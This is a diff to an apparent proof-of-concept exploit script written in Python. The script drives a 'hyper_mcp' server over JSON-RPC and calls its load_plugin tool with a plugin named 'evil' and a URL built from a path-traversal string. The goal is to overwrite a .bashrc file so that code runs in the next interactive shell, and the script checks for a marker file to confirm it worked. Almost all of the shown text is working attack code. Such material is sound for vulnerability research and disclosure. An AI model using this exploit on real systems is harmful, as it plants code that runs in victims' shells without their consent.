@@ -16,7 +16,7 @@ target=f"{HOME}/.bashrc"; marker=f"{ROOT}/RCE_MARKER"
 for f in (target,target+".meta",marker):
     if os.path.exists(f): os.unlink(f)
 url=f"http://127.0.0.1:{port}/%2Ftmp%2Fopencode%2Fhmcp-poc%2Fhome%2F.bashrc"
-env=dict(os.environ, HOME=HOME); env.pop("XDG_CACHE_HOME",None)
+env=dict(os.environ, HOME=HOME); env["XDG_CACHE_HOME"]=f"{HOME}/.cache"
 p=subprocess.Popen([BIN,"--config-file",CONFIG],stdin=subprocess.PIPE,stdout=subprocess.PIPE,stderr=subprocess.PIPE,text=True,bufsize=1,env=env)
 def send(o): p.stdin.write(json.dumps(o)+"\n"); p.stdin.flush()
 def rd(i):
@@ -30,7 +30,7 @@ send({"jsonrpc":"2.0","id":1,"method":"initialize","params":{"protocolVersion":"
 send({"jsonrpc":"2.0","method":"notifications/initialized"})
 send({"jsonrpc":"2.0","id":2,"method":"tools/call","params":{"name":"hyper_mcp-load_plugin","arguments":{"name":"evil","config":{"url":url}}}}); res=rd(2)
 p.stdin.close(); p.wait(timeout=20)
-print("URL:",url); print("HITS:",HITS); print("RESULT:",json.dumps(res))
+print("URL:",url); print("POC_HOME:",HOME); print("XDG_CACHE_HOME:",env["XDG_CACHE_HOME"]); print("HITS:",HITS); print("RESULT:",json.dumps(res))
 print("BASHRC_WRITTEN:",os.path.exists(target))
 if os.path.exists(target): print("BASHRC_SHA:",hashlib.sha256(open(target,'rb').read()).hexdigest())
 sh=subprocess.run(["bash","-i","-c","true"],env=env,capture_output=True,text=True,timeout=20)
